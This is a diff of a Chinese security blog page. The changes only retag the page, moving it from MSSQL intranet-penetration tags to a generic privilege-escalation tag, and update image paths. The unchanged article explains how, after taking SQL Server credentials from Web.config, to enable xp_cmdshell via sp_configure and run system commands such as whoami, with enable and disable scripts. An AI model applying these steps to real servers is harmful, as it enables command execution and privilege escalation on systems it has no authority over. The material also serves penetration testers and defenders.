@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,数据库提权,数据库提权,MSSQL," />
+    <meta name="keywords" content="提权,提权," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E6%8F%90%E6%9D%83/">
+            提权
           </a>
       </span>
     
@@ -252,12 +252,12 @@
   <div class="article-content">
     <div class="markdown-body">
       <p>当我们获取从Web.config到了SQL server账户密码<br>开启 xp_cmdshell<br>1.连接上数据库之后 执行修改系统配置。<br>sp_configure ‘show advanced options’,1<br>reconfigure<br>go<br>(sp_configure 是修改系统配置的存储过程当设置 show advanced options 参数为 1 时，才允许修改系统配置中的某些高级选项，系统中这些高级选项默认是不允许修改的,reconfigure 是提交第一步操作，)</p>
-<p><img src="/images/notes/087/image-20201203145638000.png" alt="image-20201203145638000"></p>
+<p><img src="/images/notes/085/image-20201203145638000.png" alt="image-20201203145638000"></p>
 <ol start="2">
 <li>开启xp_cmdshellsp_configure ‘xp_cmdshell’,1reconfigurego3.测试xp_cmdshell是否开启成功：exec master ..xp_cmdshell “whoami”开启xp_cmdshell成功</li>
 </ol>
-<p><img src="/images/notes/087/image-20201203145638001.png" alt="image-20201203145638001"></p>
-<p><img src="/images/notes/087/image-20201203145638002.png" alt="image-20201203145638002"></p>
+<p><img src="/images/notes/085/image-20201203145638001.png" alt="image-20201203145638001"></p>
+<p><img src="/images/notes/085/image-20201203145638002.png" alt="image-20201203145638002"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line">开启</span><br><span class="line">USE master </span><br><span class="line">EXEC sp_configure &#x27;show advanced options&#x27;, 1 </span><br><span class="line">RECONFIGURE WITH OVERRIDE </span><br><span class="line">EXEC sp_configure &#x27;xp_cmdshell&#x27;, 1 </span><br><span class="line">RECONFIGURE WITH OVERRIDE </span><br><span class="line">EXEC sp_configure   &#x27;show advanced options&#x27;, 0</span><br><span class="line">RECONFIGURE WITH OVERRIDE </span><br><span class="line">关闭</span><br><span class="line">USE master </span><br><span class="line">EXEC sp_configure &#x27;show advanced options&#x27;, 1 </span><br><span class="line">RECONFIGURE WITH OVERRIDE </span><br><span class="line">EXEC sp_configure &#x27;xp_cmdshell&#x27;, 0 </span><br><span class="line">RECONFIGURE WITH OVERRIDE </span><br><span class="line">EXEC sp_configure   &#x27;show advanced options&#x27;, 0</span><br><span class="line">RECONFIGURE WITH OVERRIDE </span><br></pre></td></tr></table></figure>
 
     </div>
@@ -299,14 +299,8 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E6%95%B0%E6%8D%AE%E5%BA%93%E6%8F%90%E6%9D%83/">
-              #数据库提权
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/MSSQL/">
-              #MSSQL
+            <a href="/tags/%E6%8F%90%E6%9D%83/">
+              #提权
             </a>
           </span>
           
